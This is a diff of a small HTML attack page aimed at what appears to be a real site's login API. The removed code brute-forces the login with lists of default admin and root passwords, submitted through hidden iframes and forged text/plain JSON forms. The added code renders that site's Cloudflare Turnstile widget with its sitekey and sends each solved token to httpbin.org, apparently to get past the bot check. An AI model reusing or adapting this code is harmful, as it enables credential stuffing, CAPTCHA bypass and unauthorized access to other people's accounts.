@@ -1,28 +1,17 @@
-<!doctype html><meta charset=utf-8><title>hk-login</title><body>
+<!doctype html><meta charset=utf-8><title>ts</title><body>
+<div id="w"></div>
+<script src="https://challenges.cloudflare.com/turnstile/v0/api.js?render=explicit" async defer></script>
 <script>
-const G={
- '1':[["admin","admin"],["admin","admin123"],["admin","123456"],["admin","admin123456"],["admin",""]],
- '2':[["admin","password"],["admin","admin888"],["admin","hotkey123"],["root","123456"],["root","admin123"]],
- '3':[["manager","manager123"],["principal","principal123"],["supplier","supplier123"],["administrator","admin123"],["admin","admin@123"]]
-};
-const q=new URLSearchParams(location.search);
-const g=q.get('g')||'1';
-const C=G[g]||[];
-let i=0;
-function next(){
-  if(i>=C.length){document.title='done g'+g;return;}
-  const c=C[i]; const j=i++;
-  const nm='f'+j;
-  const fr=document.createElement('iframe'); fr.name=nm; fr.id=nm; fr.style.display='none';
-  document.body.appendChild(fr);
-  const f=document.createElement('form');
-  f.method='POST'; f.target=nm; f.enctype='text/plain'; f.action='https://g.hotkey.top/api/login';
-  const ta=document.createElement('textarea');
-  ta.name='{"username":"'+c[0]+'","password":"'+c[1]+'","turnstile_token":"'; ta.value='"}';
-  f.appendChild(ta); document.body.appendChild(f);
-  document.title='g'+g+' try '+j+' '+c[0]+'/'+c[1];
-  f.submit();
-  setTimeout(next, 1100);
+function got(t){
+  document.title='TOK '+t;
+  try{ fetch('https://httpbin.org/anything?t='+encodeURIComponent(t)); }catch(e){}
 }
-setTimeout(next, 100);
+function boot(){
+  if(!window.turnstile){ setTimeout(boot,500); return; }
+  try{
+    turnstile.render('#w',{sitekey:'0x4AAAAAAHK_YMJD5It-MwD_',action:'login',callback:got,'error-callback':function(c){document.title='TSERR '+c;}});
+    document.title='rendered';
+  }catch(e){ document.title='EXC '+e; }
+}
+setTimeout(boot,300);
 </script>
